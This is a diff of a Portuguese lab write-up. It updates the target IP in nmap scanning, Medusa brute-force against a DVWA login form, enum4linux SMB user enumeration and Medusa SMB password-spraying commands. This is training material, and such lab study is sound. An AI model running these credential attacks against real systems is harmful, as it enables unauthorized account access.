@@ -55,7 +55,7 @@ Os arquivos de dicionário (`wordlists`) criados e utilizados durante os testes 
 ### Reconhecimento Inicial
 Antes dos ataques, foi realizado um escaneamento no alvo para confirmar a disponibilidade dos serviços FTP (porta 21), HTTP/DVWA (porta 80) e SMB (portas 139/445):
 ```bash
-nmap -sV 192.168.56.102
+nmap -sV 192.168.56.101
 ``` 
 
 ### Cenário 1: Força Bruta no Serviço FTP
@@ -79,7 +79,7 @@ Parâmetros utilizados:
 Para testar aplicações web, utilizou-se o módulo web-form do Medusa direcionado à página de login do DVWA (Damn Vulnerable Web Application) com nível de segurança configurado em Low:
 
 ```bash
-medusa -h 192.168.56.102 -U users.txt -P pass.txt -M web-form -m FORM:"dvwa/login.php" -m DENY-SIGNAL:"Login failed" -m FORM-DATA:"post?username=&password=&Login=Login"
+medusa -h 192.168.56.101 -U users.txt -P pass.txt -M web-form -m FORM:"dvwa/login.php" -m DENY-SIGNAL:"Login failed" -m FORM-DATA:"post?username=&password=&Login=Login"
 ```
 
 Validação: O Medusa identifica o sucesso da autenticação quando a resposta HTTP deixa de retornar a mensagem de erro definida em DENY-SIGNAL.
@@ -90,14 +90,14 @@ Diferente da força bruta tradicional (que testa muitas senhas para um único us
 ### Enumeração de usuários via SMB:
 
 ```bash
-enum4linux -U 192.168.56.102 > enum4_output.txt
+enum4linux -U 192.168.56.101 > enum4_output.txt
 ```
 
 A partir da saída gerada (enum4_output.txt), foram extraídos os nomes de usuários do sistema (smb_users.txt e smb-users.txt).
 
 ### Execução do Password Spraying com Medusa:
 ```bash
-medusa -h 192.168.56.102 -U smb-users.txt -P senhas_spray.txt -M smbnt
+medusa -h 192.168.56.101 -U smb-users.txt -P senhas_spray.txt -M smbnt
 ```
  
 O módulo smbnt realiza a autenticação contra o serviço Samba/SMB utilizando as senhas da wordlist senhas_spray.txt.
